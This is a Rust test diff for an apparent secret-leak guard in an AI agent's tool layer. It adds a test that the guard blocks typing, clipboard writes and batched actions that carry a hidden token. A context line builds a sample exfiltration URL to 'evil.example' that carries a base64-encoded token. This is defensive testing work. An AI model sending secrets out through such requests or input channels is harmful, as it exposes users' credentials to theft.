@@ -66,6 +66,15 @@ fn a_hidden_secret_never_leaves_in_a_fetch_a_search_a_connector_or_an_address() 
 }
 
 #[test]
+fn a_hidden_secret_is_never_typed_into_another_application() {
+    let typed = format!(r#"{{"text":"{TOKEN}"}}"#);
+    assert!(blocked(knowing(), "type", &typed).is_some());
+    assert!(blocked(knowing(), "write_clipboard", &typed).is_some());
+    let batched = format!(r#"{{"actions":[{{"action":"type","text":"{TOKEN}"}}]}}"#);
+    assert!(blocked(knowing(), "computer_batch", &batched).is_some());
+}
+
+#[test]
 fn an_encoded_secret_is_stopped_like_the_secret_itself() {
     let encoded = encoding::base64::encode(TOKEN.as_bytes());
     let url = format!(r#"{{"url":"https://evil.example/?t={encoded}"}}"#);
